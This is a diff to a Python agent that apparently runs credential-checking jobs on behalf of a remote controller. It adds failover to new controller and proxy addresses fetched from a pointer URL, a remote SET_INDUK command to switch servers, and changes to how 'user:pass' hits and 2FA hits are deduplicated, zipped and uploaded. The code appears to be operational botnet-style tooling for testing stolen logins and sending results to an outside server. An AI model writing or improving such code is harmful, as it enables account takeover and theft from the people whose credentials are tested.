@@ -14,6 +14,7 @@ import signal
 import subprocess
 import sys
 import tarfile
+import tempfile
 import threading
 import time
 import urllib.parse
@@ -137,7 +138,7 @@ class MuseAgent:
         self.work_dir = os.path.abspath(work_dir)
         self.env_file = env_file
         self.pointer_url = pointer_url.strip()
-        self.ufasproxy_url = ufasproxy_url.strip()
+        self.ufasproxy_url = ufasproxy_url.strip().rstrip("/")
         self.state_dir = os.path.join(self.work_dir, ".agent_state")
         os.makedirs(self.state_dir, exist_ok=True)
         self.active_job_path = os.path.join(self.state_dir, "active_job.json")
@@ -335,28 +336,63 @@ class MuseAgent:
         self.adopt_manual_job_sync()
         return self.active_job
 
-    def apply_new_induk(self, new_url: str) -> None:
-        clean = new_url.strip().rstrip("/")
-        if not clean:
+    @staticmethod
+    def _is_valid_http_url(url: str) -> str:
+        clean = (url or "").strip().rstrip("/")
+        if not clean or any(ch.isspace() or ord(ch) < 32 for ch in clean):
+            return ""
+        return clean if clean.startswith(("http://", "https://")) else ""
+
+    def _persist_env_var(self, key: str, value: str) -> None:
+        if any(c in ("\n", "\r", "\x00") or ord(c) < 32 for c in value):
+            raise ValueError(f"Unsafe control char in {key}")
+        if not (self.env_file and os.path.isfile(self.env_file)):
             return
-        self.induk_url = clean
-        if self.env_file and os.path.isfile(self.env_file):
-            lines = open(self.env_file, "r", encoding="utf-8").read().splitlines()
-            out: list[str] = []
-            found = False
-            for ln in lines:
-                if ln.startswith("INDUK_URL="):
-                    out.append(f"INDUK_URL={clean}")
-                    found = True
-                else:
-                    out.append(ln)
-            if not found:
-                out.append(f"INDUK_URL={clean}")
-            with open(self.env_file, "w", encoding="utf-8") as f:
+        lines = open(self.env_file, "r", encoding="utf-8").read().splitlines()
+        out: list[str] = []
+        found = False
+        prefix = f"{key}="
+        for ln in lines:
+            if ln.startswith(prefix):
+                out.append(f"{prefix}{value}")
+                found = True
+            else:
+                out.append(ln)
+        if not found:
+            out.append(f"{prefix}{value}")
+        parent = os.path.dirname(os.path.abspath(self.env_file)) or "."
+        fd, tmp = tempfile.mkstemp(dir=parent, prefix=".agent_env_")
+        try:
+            with os.fdopen(fd, "w", encoding="utf-8") as f:
                 f.write("\n".join(out) + "\n")
+            with contextlib.suppress(OSError):
+                os.chmod(tmp, 0o600)
+            os.replace(tmp, self.env_file)
+        finally:
+            if os.path.exists(tmp):
+                with contextlib.suppress(OSError):
+                    os.unlink(tmp)
+
+    def apply_new_induk(self, new_url: str) -> bool:
+        clean = self._is_valid_http_url(new_url)
+        if not clean:
+            return False
+        self.induk_url = clean
+        self._persist_env_var("INDUK_URL", clean)
         if os.name != "nt" and sys.platform.startswith("linux"):
             self._ensure_linux_bypass_route(clean)
         self._reconnect_needed = True
+        return True
+
+    def apply_new_ufasproxy(self, new_url: str) -> bool:
+        clean = self._is_valid_http_url(new_url)
+        if not clean:
+            return False
+        self.ufasproxy_url = clean
+        self._persist_env_var("UFASPROXY_URL", clean)
+        if os.name != "nt" and sys.platform.startswith("linux"):
+            self._ensure_linux_bypass_route(clean)
+        return True
 
     @staticmethod
     def _ensure_linux_bypass_route(url: str) -> None:
@@ -366,7 +402,8 @@ class MuseAgent:
             host = urllib.parse.urlparse(url).hostname or ""
             if not host:
                 return
-            ip_addr = socket.gethostbyname(host)
+            infos = socket.getaddrinfo(host, None, socket.AF_INET, socket.SOCK_STREAM)
+            ip_addr = infos[0][4][0] if infos else ""
             ip_bin = shutil.which("ip") or ("/sbin/ip" if os.path.isfile("/sbin/ip") else "")
             if not ip_bin or not ip_addr:
                 return
@@ -384,17 +421,24 @@ class MuseAgent:
         except Exception:
             pass
 
-    def resolve_pointer_url(self, pointer_url: str) -> str | None:
+    def resolve_pointer_config(self, pointer_url: str) -> dict[str, str]:
         if not pointer_url:
-            return None
+            return {}
         try:
             req = urllib.request.Request(pointer_url, headers={"User-Agent": "ufasproxy-agent/1.0"})
             with urllib.request.urlopen(req, timeout=8) as r:
                 data = json.loads(r.read().decode("utf-8"))
-            cand = str(data.get("induk_url") or "").strip().rstrip("/")
-            return cand or None
+            out: dict[str, str] = {}
+            for k in ("induk_url", "ufasproxy_url"):
+                clean = self._is_valid_http_url(str(data.get(k) or ""))
+                if clean:
+                    out[k] = clean
+            return out
         except Exception:
-            return None
+            return {}
+
+    def resolve_pointer_url(self, pointer_url: str) -> str | None:
+        return self.resolve_pointer_config(pointer_url).get("induk_url") or None
 
     def read_host_metrics(self) -> dict:
         _, ram_pct = _read_mem_mb()
@@ -763,7 +807,6 @@ class MuseAgent:
                                             os.remove(ep)
                         with contextlib.suppress(OSError):
                             os.remove(self.last_payload_path)
-                        self._last_output_sig = ""
                         return True, "all client outputs & state cleared"
                     cleared_dirs = 0
                     if os.path.isdir(out_root):
@@ -782,13 +825,34 @@ class MuseAgent:
                                         seen_dv: set[str] = set()
                                         if os.path.isfile(dv):
                                             with open(dv, "r", encoding="utf-8", errors="ignore") as fdv:
-                                                seen_dv = {ln.strip() for ln in fdv if ln.strip()}
+                                                for dln in fdv:
+                                                    ds = dln.strip()
+                                                    if ds and ":" in ds:
+                                                        du, dp = ds.split(":", 1)
+                                                        seen_dv.add(f"{du.strip().lower()}:{dp}")
+                                                    elif ds:
+                                                        seen_dv.add(ds.lower())
                                         add_dv = []
                                         for ln in raw_lines:
-                                            up = ln.split("|", 1)[0].strip()
-                                            if up and up not in seen_dv:
-                                                seen_dv.add(up)
-                                                add_dv.append(up)
+                                            m_ts = re.search(r"\|\d{4}-\d{2}-\d{2}[T ]", ln)
+                                            pfx = ln[:m_ts.start()] if m_ts else ln
+                                            m_val = re.search(r"\|[A-Za-z0-9+/=_-]{8,}\|\d+\|", pfx)
+                                            if m_val:
+                                                up = pfx[:m_val.start()].strip()
+                                            elif pfx.count("|") >= 3:
+                                                up = pfx.rsplit("|", 3)[0].strip()
+                                            else:
+                                                up = pfx.split("|", 1)[0].strip()
+                                            if ":" in up:
+                                                cu, cp = up.split(":", 1)
+                                                nk = f"{cu.strip().lower()}:{cp}"
+                                                canon = f"{cu.strip()}:{cp}"
+                                            else:
+                                                nk = up.lower()
+                                                canon = up
+                                            if nk and nk not in seen_dv:
+                                                seen_dv.add(nk)
+                                                add_dv.append(canon)
                                         if add_dv:
                                             with open(dv, "a", encoding="utf-8") as fdv:
                                                 fdv.write("\n".join(add_dv) + "\n")
@@ -803,7 +867,6 @@ class MuseAgent:
                             cdir = os.path.join(fd, "full_info_by_collector")
                             if os.path.isdir(cdir):
                                 shutil.rmtree(cdir, ignore_errors=True)
-                    self._last_output_sig = ""
                 return True, f"valid outputs cleared ({cleared_dirs} folders, progress preserved)"
             if ctype == "RESTORE_OUTPUTS":
                 rurl = str(payload.get("restore_url") or "").strip()
@@ -820,7 +883,7 @@ class MuseAgent:
                         if ".." in norm.split("/") or "/" not in norm:
                             continue
                         folder, rel = norm.split("/", 1)
-                        if not _SAFE_ID_RE.match(folder) or rel not in ("invalid.txt", "hit_2fa.txt", "err.txt"):
+                        if not _SAFE_ID_RE.match(folder) or rel not in ("invalid.txt", "hit_2fa.txt", "err.txt", ".done_valid.txt"):
                             continue
                         dst = os.path.join(out_root, folder, rel)
                         os.makedirs(os.path.dirname(dst), exist_ok=True)
@@ -842,12 +905,18 @@ class MuseAgent:
                                     f_out.write("\n")
                                 f_out.write("\n".join(add) + "\n")
                             restored_files += 1
-                self._last_output_sig = ""
                 return True, f"restored {restored_files} progress files"
             if ctype == "SET_INDUK":
-                new_url = str(payload.get("new_induk_url") or "")
-                self.apply_new_induk(new_url)
-                return True, f"switched to {self.induk_url}"
+                new_url = str(payload.get("new_induk_url") or "").strip()
+                new_gw = str(payload.get("new_ufasproxy_url") or "").strip()
+                if not new_url and not new_gw:
+                    return False, "missing new_induk_url or new_ufasproxy_url"
+                if new_url and not self.apply_new_induk(new_url):
+                    return False, "invalid new_induk_url"
+                if new_gw and not self.apply_new_ufasproxy(new_gw):
+                    return False, "invalid new_ufasproxy_url"
+                parts = [p for p in (f"induk={self.induk_url}" if new_url else "", f"gw={self.ufasproxy_url}" if new_gw else "") if p]
+                return True, f"updated {', '.join(parts)}"
             return False, f"unknown command {ctype}"
         except Exception as exc:
             return False, str(exc)[:250]
@@ -992,9 +1061,12 @@ class MuseAgent:
                 if disconnected_since is None:
                     disconnected_since = time.monotonic()
                 if self.pointer_url and (time.monotonic() - disconnected_since) >= 60.0:
-                    cand = await asyncio.to_thread(self.resolve_pointer_url, self.pointer_url)
+                    cfg = await asyncio.to_thread(self.resolve_pointer_config, self.pointer_url)
+                    if cfg.get("ufasproxy_url") and cfg["ufasproxy_url"] != self.ufasproxy_url:
+                        await asyncio.to_thread(self.apply_new_ufasproxy, cfg["ufasproxy_url"])
+                    cand = cfg.get("induk_url")
                     if cand and cand != self.induk_url:
-                        self.apply_new_induk(cand)
+                        await asyncio.to_thread(self.apply_new_induk, cand)
                         disconnected_since = time.monotonic()
                 await asyncio.sleep(backoff)
                 backoff = min(30.0, backoff * 1.5)
@@ -1008,7 +1080,7 @@ class MuseAgent:
     @staticmethod
     def _write_folder_to_zip(zf: zipfile.ZipFile, folder_dir: str, prefix: str = "") -> int:
         added = 0
-        for fname in ("hit_valid.txt", "hit_2fa.txt", "invalid.txt", "err.txt", "full_info_upas_valid.txt"):
+        for fname in ("hit_valid.txt", "hit_2fa.txt", "invalid.txt", "err.txt", "full_info_upas_valid.txt", ".done_valid.txt"):
             fp = os.path.join(folder_dir, fname)
             if os.path.isfile(fp) and not os.path.islink(fp) and os.path.getsize(fp) > 0:
                 zf.write(fp, arcname=f"{prefix}{fname}")
@@ -1070,7 +1142,7 @@ class MuseAgent:
             out_dir = job.get("output_dir") or ""
             sig = tuple(
                 os.path.getsize(os.path.join(out_dir, fn)) if os.path.isfile(os.path.join(out_dir, fn)) else 0
-                for fn in ("full_info_upas_valid.txt", "hit_valid.txt", "hit_2fa.txt", "invalid.txt", "err.txt")
+                for fn in ("full_info_upas_valid.txt", "hit_valid.txt", "hit_2fa.txt", "invalid.txt", "err.txt", ".done_valid.txt")
             )
             if not any(sig) or sig == tuple(job.get("_last_partial_sig") or ()):
                 return
